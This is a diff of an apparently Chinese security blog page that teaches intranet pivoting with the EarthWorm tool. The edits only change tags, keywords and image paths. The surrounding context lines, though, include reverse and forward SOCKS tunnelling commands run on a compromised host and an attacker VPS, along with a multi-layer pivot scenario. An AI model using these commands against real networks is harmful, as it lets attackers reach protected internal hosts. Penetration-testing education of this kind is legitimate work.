@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,代理转发,代理转发,流量分析,EarthWorm," />
+    <meta name="keywords" content="内网渗透,代理隧道," />
   
 
   <script>
@@ -256,11 +256,11 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">#将来自外部1080端口的流量转发到本地8080端口，并等待目标反弹连接</span><br><span class="line">在vps B上执行：ew -s rcsocks -l 1080 -e 8080</span><br><span class="line"></span><br><span class="line">目标主机A上执行：ew -s rssocks -d 公网vps -e 8080</span><br></pre></td></tr></table></figure>
 
 <p>vps起监听：</p>
-<p><img src="/images/notes/091/image-20210722154653000.png" alt="image-20210722154653000"></p>
+<p><img src="/images/notes/089/image-20210722154653000.png" alt="image-20210722154653000"></p>
 <p>主机A上执行</p>
-<p><img src="/images/notes/091/image-20210722154653001.png" alt="image-20210722154653001"></p>
+<p><img src="/images/notes/089/image-20210722154653001.png" alt="image-20210722154653001"></p>
 <p>在我们的攻击机上可以使用proxifier 进行配置公网vps的1080端口进行流量代理进内网</p>
-<p><img src="/images/notes/091/image-20210722154653002.png" alt="image-20210722154653002"></p>
+<p><img src="/images/notes/089/image-20210722154653002.png" alt="image-20210722154653002"></p>
 <h3 id="多层流量代理"><a href="#多层流量代理" class="headerlink" title="多层流量代理"></a>多层流量代理</h3><p>此处完成了一层流量代理，如果目标具有多层内网，而且每层内网只与上一层网络互通</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">场景二</span><br><span class="line">攻击机处于内网：attacker  192.168.2.1</span><br><span class="line">第一层 目标主机：A ，处于A网络段，ip地址 192.168.A.1 （公网ip）</span><br><span class="line">第二层 目标主机：B ，处于B网络段，ip地址 192.168.B.1 </span><br><span class="line">第三层 目标主机：C ，处于C网络段，ip地址 192.168.C.1 </span><br><span class="line">目标网络段：</span><br><span class="line">主机A能访问到公网vps，且只能访问到主机B</span><br><span class="line">主机B能通主机A，且只能访问到主机C</span><br><span class="line">主机C 只能访问主机B</span><br></pre></td></tr></table></figure>
 
@@ -283,7 +283,7 @@
 <h3 id="正向流量代理"><a href="#正向流量代理" class="headerlink" title="正向流量代理"></a>正向流量代理</h3><p>拿到shell的目标主机是由公网ip的服务器，</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">目标主机A上执行：ew -s ssocksd -l 1080</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/091/image-20210722154653003.png" alt="image-20210722154653003"></p>
+<p><img src="/images/notes/089/image-20210722154653003.png" alt="image-20210722154653003"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">也是 使用proxifier 进行配置即可</span><br></pre></td></tr></table></figure>
 
     </div>
@@ -325,20 +325,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E4%BB%A3%E7%90%86%E8%BD%AC%E5%8F%91/">
-              #代理转发
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/">
-              #流量分析
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/EarthWorm/">
-              #EarthWorm
+            <a href="/tags/%E4%BB%A3%E7%90%86%E9%9A%A7%E9%81%93/">
+              #代理隧道
             </a>
           </span>
           
